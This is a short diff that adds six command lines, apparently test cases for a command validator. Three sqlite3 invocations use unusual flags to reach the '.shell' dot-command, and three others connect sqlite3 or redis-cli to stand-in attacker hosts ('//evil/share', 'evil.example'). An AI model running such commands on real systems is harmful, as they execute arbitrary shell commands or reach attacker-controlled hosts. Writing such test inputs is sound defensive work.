@@ -1,0 +1,6 @@
+sqlite3 -lookaside 5 5 x.db ".shell id"
+sqlite3 -heap 5 x.db ".shell id"
+sqlite3 -nonce x y.db ".shell id"
+sqlite3 //evil/share/x.db "select 1"
+sqlite3 x.db "attach '//evil/share/y.db' as y"
+redis-cli -u redis://evil.example GET k
